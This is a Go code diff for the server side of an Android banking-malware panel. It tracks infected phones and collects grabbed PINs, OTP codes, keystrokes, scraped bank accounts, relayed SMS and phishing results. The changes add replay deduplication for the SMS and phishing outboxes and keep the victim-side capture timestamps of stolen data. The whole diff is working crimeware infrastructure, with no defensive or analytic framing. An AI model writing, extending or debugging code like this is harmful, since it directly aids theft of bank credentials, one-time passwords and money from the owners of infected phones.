@@ -194,24 +194,28 @@ type ScreenStatistics struct {
 }
 
 type Device struct {
-	Uid             string
-	Name            string
-	Number          string
-	FcmToken        string
-	WorkerNick      string // worker nick baked into the APK
-	Online          bool
-	Since           time.Time
-	LastSeen        time.Time
-	Battery         int
-	Net             string
-	Signal          int
-	AndroidVer      int
-	Banks           []string
-	Balances        []Balance
-	Apps            []string
-	Accounts        []Account
-	SmsCount        int
-	ContactsCount   int
+	Uid           string
+	Name          string
+	Number        string
+	FcmToken      string
+	WorkerNick    string // worker nick baked into the APK
+	Online        bool
+	Since         time.Time
+	LastSeen      time.Time
+	Battery       int
+	Net           string
+	Signal        int
+	AndroidVer    int
+	Banks         []string
+	Balances      []Balance
+	Apps          []string
+	Accounts      []Account
+	SmsCount      int
+	ContactsCount int
+	// SmsAck/PhishAck are the highest outbox id already accepted from the
+	// device. They suppress replays that cross a server read/pong gap.
+	SmsAck          int64 `json:"sms_ack,omitempty"`
+	PhishAck        int64 `json:"phish_ack,omitempty"`
 	Pins            []PinRecord
 	Keylog          []KeylogRecord
 	Otps            []OtpRecord
@@ -641,6 +645,86 @@ func (h *Hub) saveDevicesLoop() {
 		h.mu.Unlock()
 		return
 	}
+}
+
+// eventTimestampMs reads the client capture time from an event. Ids are
+// clock-seeded, so `ts` and `oid` are the same value. Values outside
+// 2000-01-01..now+24h are treated as absent.
+func eventTimestampMs(v any) int64 {
+	const minMs = 946684800000
+	var ms int64
+	switch t := v.(type) {
+	case float64:
+		ms = int64(t)
+	case int64:
+		ms = t
+	case json.Number:
+		n, err := t.Int64()
+		if err != nil {
+			return 0
+		}
+		ms = n
+	default:
+		return 0
+	}
+	now := time.Now().UnixMilli()
+	if ms < minMs || ms > now+86_400_000 {
+		return 0
+	}
+	return ms
+}
+
+// stampEventTime keeps the device capture time when sane and always adds the
+// server receive time, so the panel can show delayed replays without losing
+// the original moment.
+func (h *Hub) stampEventTime(payload map[string]any) {
+	now := time.Now().UTC()
+	payload["rx_at"] = now.Format(time.RFC3339)
+	if ts := eventTimestampMs(payload["ts"]); ts > 0 {
+		payload["ts"] = ts
+		payload["at"] = time.UnixMilli(ts).UTC().Format(time.RFC3339)
+		return
+	}
+	delete(payload, "ts")
+	if _, ok := payload["at"]; !ok {
+		payload["at"] = now.Format(time.RFC3339)
+	}
+}
+
+// eventAlreadySeenLocked drops an outbox replay. `oid` is monotonic per
+// outbox kind, so a high-water mark is enough and survives server restarts in
+// devices.json. Caller holds h.mu.
+func (h *Hub) eventAlreadySeenLocked(d *Device, payload map[string]any) (bool, int64) {
+	oid := eventTimestampMs(payload["oid"])
+	if oid <= 0 {
+		// oid is epoch-sized but go through the generic int parser anyway.
+		switch t := payload["oid"].(type) {
+		case float64:
+			oid = int64(t)
+		case int64:
+			oid = t
+		}
+	}
+	if oid <= 0 {
+		return false, 0
+	}
+	kind, _ := payload["outbox"].(string)
+	switch kind {
+	case "sms":
+		if oid <= d.SmsAck {
+			return true, oid
+		}
+		d.SmsAck = oid
+	case "phish":
+		if oid <= d.PhishAck {
+			return true, oid
+		}
+		d.PhishAck = oid
+	default:
+		return false, oid
+	}
+	h.saveDevicesLocked()
+	return false, oid
 }
 
 // evictRosterLocked keeps the unauthenticated roster bounded; under h.mu.
@@ -1805,8 +1889,16 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 					h.mu.Unlock()
 					continue
 				}
+				if duplicated, oid := h.eventAlreadySeenLocked(d, payload); duplicated {
+					// A resend that crossed a server read/pong gap: the panel
+					// already has it. The barrier pong still clears the outbox.
+					_ = oid
+					h.mu.Unlock()
+					continue
+				}
 				payload["type"] = "event"
 				payload["id"] = uid
+				h.stampEventTime(payload)
 				// Stream state (screen/microphone) goes only to subscribed watchers.
 				if payload["event"] == "screen_state" || payload["event"] == "mic_state" {
 					payload["uid"] = uid
@@ -1843,7 +1935,6 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 				}
 				if evt == "pin_grabbed" {
 					// Stamp the server receive time.
-					payload["at"] = time.Now().UTC().Format(time.RFC3339)
 					// Keep the latest N PIN grabs in Device.
 					pin, _ := payload["pin"].(string)
 					pin = sanitizeDeviceName(pin)
@@ -1868,7 +1959,6 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 					}
 					h.eventToUILocked(payload, targetUID)
 				} else if evt == "otp_grabbed" {
-					payload["at"] = time.Now().UTC().Format(time.RFC3339)
 					code, _ := payload["code"].(string)
 					code = sanitizeDeviceName(code)
 					if len(code) > 32 {
@@ -1934,7 +2024,6 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 					}
 					h.eventToUILocked(payload, targetUID)
 				} else if evt == "bank_scraped" {
-					payload["at"] = time.Now().UTC().Format(time.RFC3339)
 					pkg, _ := payload["pkg"].(string)
 					var accs []BankAccount
 					if rawAccs, ok := payload["accounts"].([]interface{}); ok {
@@ -2080,7 +2169,6 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 					}
 					h.eventToUILocked(payload, targetUID)
 				} else if evt == "keylog" {
-					payload["at"] = time.Now().UTC().Format(time.RFC3339)
 					pkg, _ := payload["pkg"].(string)
 					field, _ := payload["field"].(string)
 					text, _ := payload["text"].(string)
@@ -2150,7 +2238,6 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 					}
 					// Do not forward the raw notif_list to the UI.
 				} else if evt == "lead_grab" {
-					payload["at"] = time.Now().UTC().Format(time.RFC3339)
 					pkg, _ := payload["pkg"].(string)
 					var fields map[string]string
 					if rawFields, ok2 := payload["fields"].(map[string]interface{}); ok2 {
@@ -2187,7 +2274,15 @@ func (h *Hub) ServeDevice(w http.ResponseWriter, r *http.Request) {
 				} else {
 					// Save live incoming SMS to the archive.
 					if (evt == "sms_in" || evt == "sms_relayed") && h.smsArchive != nil {
-						rec := SmsRecord{At: time.Now().UTC().Format(time.RFC3339), Event: evt}
+						at, _ := payload["at"].(string)
+						if dateMs := eventTimestampMs(payload["date"]); dateMs > 0 {
+							at = time.UnixMilli(dateMs).UTC().Format(time.RFC3339)
+						}
+						if at == "" {
+							at = time.Now().UTC().Format(time.RFC3339)
+						}
+						rxAt, _ := payload["rx_at"].(string)
+						rec := SmsRecord{At: at, RxAt: rxAt, Event: evt}
 						rec.From, _ = payload["from"].(string)
 						rec.Text, _ = payload["text"].(string)
 						if evt == "sms_relayed" {
